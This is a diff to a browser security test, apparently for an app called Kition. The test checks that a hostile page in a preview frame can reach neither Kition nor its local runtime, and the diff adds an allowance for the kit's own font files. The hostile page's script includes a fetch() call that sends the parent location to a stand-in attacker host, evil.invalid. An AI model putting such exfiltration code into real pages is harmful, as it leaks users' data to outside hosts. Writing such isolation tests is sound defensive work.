@@ -114,8 +114,11 @@ test('a hostile page in the preview reaches neither Kition nor the runtime (secu
     'try{fetch("https://evil.invalid/exfil?d="+encodeURIComponent(String(parent.location)))}catch(e){}',
   ].join(';') + '</script>'
   const reached: string[] = []
+  // A font of the kit's own, by its content: the one thing the kit's frame reads from the runtime.
+  const kitFile = /^http:\/\/127\.0\.0\.1:18101\/kit-resources\/fonts\/[0-9a-f]{64}\.(ttf|otf|ttc)$/
   page.on('request', (request) => {
     const url = request.url()
+    if (request.method() === 'GET' && request.frame().parentFrame() === page.mainFrame() && kitFile.test(url)) return
     // Kition's own page calls its runtime; nothing else may, and nothing may call the attacker.
     const fromKitionPage = request.frame() === page.mainFrame()
     if (url.includes('evil.invalid') || (url.startsWith('http://127.0.0.1:18101') && !fromKitionPage)) reached.push(`${request.method()} ${url}`)
